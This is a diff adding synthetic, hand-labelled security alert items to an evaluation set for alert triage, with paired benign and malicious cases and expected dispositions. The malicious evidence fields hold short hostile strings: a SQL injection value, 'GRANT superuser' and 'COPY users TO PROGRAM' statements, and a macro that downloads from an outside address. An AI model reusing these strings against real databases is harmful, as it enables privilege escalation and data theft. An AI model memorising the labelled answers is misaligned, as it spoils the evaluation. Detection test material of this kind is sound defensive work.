+      "rule_id": "dev-network-internal-scan",
+      "title": "Internal port scan",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1046"
+      ],
+      "decisive_evidence": "The source is the vulnerability scanner running its weekly job.",
+      "evidence": {
+        "sourceIp": "192.0.2.5",
+        "sourceRole": "vulnerability scanner appliance",
+        "ports": "1-1024",
+        "targets": 900,
+        "schedule": "weekly, Sunday 01:00",
+        "actual": "Sunday 01:00"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-SCAN-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "scanner_or_security_tooling"
+    },
+    {
+      "id": "DEV-SCAN-M",
+      "pair_id": "DEV-SCAN",
+      "twin_of": "DEV-SCAN-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "network",
+      "vendor": "palo_alto",
+      "rule_id": "dev-network-internal-scan",
+      "title": "Internal port scan",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1046"
+      ],
+      "decisive_evidence": "The source is a receptionist's laptop that has never scanned, and it went on to connect.",
+      "evidence": {
+        "sourceIp": "192.0.2.143",
+        "sourceRole": "reception laptop",
+        "ports": "22,445,3389",
+        "targets": 254,
+        "schedule": null,
+        "followedBy": "SMB sessions opened to 9 servers"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-SCAN-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-DNS-B",
+      "pair_id": "DEV-DNS",
+      "twin_of": "DEV-DNS-M",
+      "expected_disposition": "false_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "network",
+      "vendor": "zscaler",
+      "rule_id": "dev-network-long-dns",
+      "title": "Unusually long DNS queries",
+      "severity": "high",
+      "expected_techniques": [
+        "T1048.003"
+      ],
+      "decisive_evidence": "The names are the antivirus vendor's cloud lookup format, resolved for every host.",
+      "evidence": {
+        "domain": "avqs.vendor-lookup.example.com",
+        "domainOwner": "antivirus vendor file reputation service",
+        "queriesPerHost": "20 to 60 a day",
+        "hosts": 1900,
+        "txtResponses": 0,
+        "payloadEntropy": "file hash format"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-DNS-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "scanner_or_security_tooling"
+    },
+    {
+      "id": "DEV-DNS-M",
+      "pair_id": "DEV-DNS",
+      "twin_of": "DEV-DNS-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "network",
+      "vendor": "zscaler",
+      "rule_id": "dev-network-long-dns",
+      "title": "Unusually long DNS queries",
+      "severity": "high",
+      "expected_techniques": [
+        "T1048.003"
+      ],
+      "decisive_evidence": "One host sent thousands of high-entropy names to a new domain and got TXT replies.",
+      "evidence": {
+        "domain": "t.qz-data.example.net",
+        "domainOwner": "registered 2 days ago",
+        "queriesPerHost": 18400,
+        "hosts": 1,
+        "txtResponses": 18211,
+        "bytesEncodedOut": "about 3 MB"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-DNS-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-ATTACH-B",
+      "pair_id": "DEV-ATTACH",
+      "twin_of": "DEV-ATTACH-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "email",
+      "vendor": "email_security",
+      "rule_id": "dev-email-macro-attachment",
+      "title": "Attachment with a macro delivered",
+      "severity": "high",
+      "expected_techniques": [
+        "T1566.001"
+      ],
+      "decisive_evidence": "The finance team's own signed template, sent internally every month.",
+      "evidence": {
+        "sender": "finance-reports@example.com",
+        "spf": "pass",
+        "dkim": "pass",
+        "attachment": "month-end.xlsm",
+        "macroSigner": "Example Corp internal CA",
+        "sandbox": "no network or process activity",
+        "sentMonthlySince": "2024"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-ATTACH-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "backup_job"
+    },
+    {
+      "id": "DEV-ATTACH-M",
+      "pair_id": "DEV-ATTACH",
+      "twin_of": "DEV-ATTACH-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "email",
+      "vendor": "email_security",
+      "rule_id": "dev-email-macro-attachment",
+      "title": "Attachment with a macro delivered",
+      "severity": "high",
+      "expected_techniques": [
+        "T1566.001"
+      ],
+      "decisive_evidence": "An outside sender posing as a supplier; the sandbox saw a download and one user opened it.",
+      "evidence": {
+        "sender": "accounts@supp1ier.example.net",
+        "spf": "fail",
+        "dkim": null,
+        "attachment": "overdue.xlsm",
+        "macroSigner": null,
+        "sandbox": "starts powershell, downloads from 203.0.113.18",
+        "opened": "1 recipient, macro enabled"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-ATTACH-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-DUMP-B",
+      "pair_id": "DEV-DUMP",
+      "twin_of": "DEV-DUMP-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "database",
+      "vendor": "postgres_audit",
+      "rule_id": "dev-database-role-granted",
+      "title": "Superuser role granted",
+      "severity": "critical",
+      "expected_techniques": [
+        "T1078"
+      ],
+      "decisive_evidence": "The on-call engineer was elevated during an incident and it expired.",
+      "evidence": {
+        "statement": "GRANT superuser TO oncall_dba",
+        "grantedBy": "access-broker",
+        "incident": "INC-9001 replication failure",
+        "expiresAfterMinutes": 60,
+        "revokedAt": "52 minutes later",
+        "sessionRecorded": true
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-DUMP-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "break_glass_with_ticket"
+    },
+    {
+      "id": "DEV-DUMP-M",
+      "pair_id": "DEV-DUMP",
+      "twin_of": "DEV-DUMP-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "database",
+      "vendor": "postgres_audit",
+      "rule_id": "dev-database-role-granted",
+      "title": "Superuser role granted",
+      "severity": "critical",
+      "expected_techniques": [
+        "T1078"
+      ],
+      "decisive_evidence": "An application account granted itself the role after an injection-shaped query.",
+      "evidence": {
+        "statement": "GRANT superuser TO app_web",
+        "grantedBy": "app_web",
+        "incident": null,
+        "expiresAfterMinutes": null,
+        "precedingStatement": "SELECT name FROM items WHERE id=1 OR 1=1; --",
+        "followedBy": "COPY users TO PROGRAM"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-DUMP-M",
+        "license": "AGPL-3.0-only"
+      }
+    }
+  ]
+}
